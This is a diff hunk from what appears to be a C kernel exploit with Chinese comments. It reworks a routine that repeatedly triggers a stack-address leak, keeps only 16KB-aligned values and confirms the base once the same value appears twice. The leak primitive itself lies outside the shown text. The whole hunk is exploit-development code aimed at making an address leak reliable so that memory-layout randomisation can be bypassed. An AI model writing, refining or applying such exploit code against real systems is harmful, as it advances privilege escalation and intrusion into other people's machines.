@@ -2583,18 +2583,33 @@ static void leak_own_stack(void)
 }
 
 /* ★A330: 栈泄漏交叉校验 —— 连续两次独立采样必须给出同一 base，否则重试（最多 10 轮） */
-static void leak_own_stack_verify(void)
+static void leak_own_stack_verify(void)   /* ★A450: 多轮采样 + 只收 16KB 对齐 + 众数（≥2 次）确认 */
 {
-    uint64_t prev = 0; int same = 0, t;
-    for (t = 0; t < 10; t++) {
+    uint64_t cand[8]; int cnt[8]; int nc = 0, t, k;
+    uint64_t best = 0; int bestc = 0;
+    for (t = 0; t < 8; t++) {
         g_stack_base = 0;
         leak_own_stack();
-        if (!g_stack_base) continue;
-        if (prev && prev == g_stack_base && !(g_stack_base & 0x3fffUL)) { same = 1; break; }   /* A447: 只认 16KB 对齐 */
-        prev = g_stack_base;
+        {
+            uint64_t v = g_stack_base;
+            if (!v) continue;
+            if (v & 0x3fffUL) continue;                 /* 非对齐样本直接丢 */
+            for (k = 0; k < nc; k++) if (cand[k] == v) break;
+            if (k == nc) { if (nc >= 8) continue; cand[nc] = v; cnt[nc] = 0; nc++; }
+            cnt[k]++;
+            if (cnt[k] > bestc) { bestc = cnt[k]; best = v; }
+            if (bestc >= 2) break;                      /* 两次独立一致 ⇒ 采用 */
+        }
     }
-    if (same) { g_stack_base = prev; printf("[+] stack leak confirmed %#lx\n", (unsigned long)g_stack_base); }
-    else { printf("[!] stack leak UNSTABLE prev=%#lx last=%#lx\n", (unsigned long)prev, (unsigned long)g_stack_base); }
+    if (bestc >= 2) {
+        g_stack_base = best;
+        printf("[+] stack leak confirmed %#lx x%d\n", (unsigned long)best, bestc);
+        mark("stack-confirmed");
+    } else {
+        g_stack_base = 0;
+        printf("[!] stack leak unreliable (best=%#lx x%d nc=%d)\n", (unsigned long)best, bestc, nc);
+        mark("stack-unreliable");
+    }
     fflush(stdout);
 }
 
